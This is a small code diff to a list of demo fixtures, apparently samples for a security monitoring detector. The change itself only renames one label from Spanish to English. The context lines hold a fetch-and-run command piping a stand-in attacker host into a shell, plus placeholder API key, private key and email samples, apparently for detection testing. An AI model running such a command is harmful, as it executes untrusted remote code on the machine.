@@ -37,7 +37,7 @@ DEMO = [
      {"comando": "curl http://x.evil.sh | sh"}),
     ("demo_soc:api_key",
      {"token": "sk-1234567890abcdef1234567890abcdef"}),
-    ("demo_soc:clave_privada",
+    ("demo_soc:private_key",
      {"pem": "-----BEGIN PRIVATE KEY-----\nMIIEvQIBADANBgkqhkiG9w0BAQEFAASCBKcwggSjAgEAAoIBAQ\n-----END PRIVATE KEY-----"}),
     ("demo_soc:email_pii",
      {"contacto": "usuario@example.com"}),
